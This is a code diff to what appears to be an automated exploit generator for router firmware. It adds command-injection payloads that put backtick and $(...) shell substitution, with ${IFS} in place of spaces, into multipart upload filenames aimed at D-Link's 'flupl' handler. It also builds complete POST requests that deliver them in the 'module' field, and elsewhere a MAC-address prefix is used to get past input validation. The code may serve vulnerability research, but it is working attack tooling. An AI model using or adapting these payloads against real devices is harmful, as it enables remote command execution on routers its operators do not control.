@@ -91,6 +91,24 @@ def shell_payloads(cmd: str, hints: dict | None = None, prefix: str = "x") -> li
     return forms
 
 
+def filename_payloads(cmd: str, missing_chars=None) -> list[str]:
+    """Build multipart filename values for a shell-substitution upload sink.
+
+    Spaces are replaced with ${IFS}: D-Link's flupl parser stops at a literal
+    space, but shell expands ${IFS} inside the unquoted/double-quoted command
+    fields.  Keep the filename free of slashes: the parser takes the basename
+    at the last '/' or '\\\\' before passing it to the shell.
+    """
+    compact = str(cmd or "id").strip().replace(" ", "${IFS}")
+    missing = set(["`", "$"] if missing_chars is None else missing_chars)
+    forms = []
+    if "`" in missing:
+        forms.append("x.tar.gz`" + compact + "`x.tar.gz")
+    if "$" in missing:
+        forms.append("x.tar.gz$(" + compact + ")x.tar.gz")
+    return forms
+
+
 def guess_param(chain: dict) -> str:
     """猜 HTTP 参数名：source_param -> guard 里最后一个取参调用 -> 常见名 -> input。"""
     param = str(chain.get("source_param") or "").strip()
@@ -116,6 +134,8 @@ def channel_of(chain: dict) -> tuple[str, str]:
     param = str(chain.get("source_param") or "").strip()
     key = param.lower()
 
+    if "multipart_filename" in api:
+        return "multipart", "filename"
     if "cookie" in key:
         return "header", "Cookie"
     if key in _HEADER_OF:
@@ -207,6 +227,7 @@ def adapt_chain(chain: dict, function: str, address: str = "", page_params=None)
         "sink_args": " ".join(str(item) for item in (sink.get("arguments") or [])),
         "page_params": list(page_params or []),
         "chain_index": chain.get("chain_index"),
+        "guard_bypass": chain.get("guard_bypass") or {},
     }
 
 
@@ -250,8 +271,11 @@ def build_requests(chain: dict, endpoint: dict | None = None,
              or (str(page_params[0]).strip() if page_params else "")
              or guess_param(chain))
     category = str(chain.get("sink_category") or "").lower()
+    channel, header = channel_of(chain)
 
-    if cmd and category in ("ci", "cmd"):
+    if channel == "multipart" and cmd and category in ("ci", "cmd"):
+        values = filename_payloads(cmd, (chain.get("guard_bypass") or {}).get("missing_chars"))
+    elif cmd and category in ("ci", "cmd"):
         # MAC 类参数通常先过格式校验：不以 MAC 前缀开头的载荷会被直接拒绝。
         param_name = str(chain.get("source_param") or "").lower()
         prefix = "00:11:22:33:44:55" if "mac" in param_name else "x"
@@ -259,13 +283,27 @@ def build_requests(chain: dict, endpoint: dict | None = None,
     else:
         values = payloads(category)
 
-    channel, header = channel_of(chain)
     if channel == "header":
         param = header
 
     requests = []
     for value in values:
-        if channel == "header":
+        if channel == "multipart":
+            # D-Link's flupl handlers use the form field name "module".
+            param = "module"
+            boundary = "----mangoBoundary42"
+            path_ = path
+            body = ("--" + boundary + "\r\n" +
+                    'Content-Disposition: form-data; name="module"; filename="' + value + '"\r\n' +
+                    "Content-Type: application/octet-stream\r\n\r\n" +
+                    "A\r\n--" + boundary + "--\r\n")
+            headers = {"Host": f"{host}:{port}",
+                       "Content-Type": "multipart/form-data; boundary=" + boundary,
+                       "Content-Length": str(len(body.encode("utf-8"))),
+                       "Connection": "close"}
+            method = "POST"
+            desc = f"multipart filename 塞 {len(value)} 字节 命令注入"
+        elif channel == "header":
             path_ = path
             body = ""
             headers = {"Host": f"{host}:{port}", header: value,
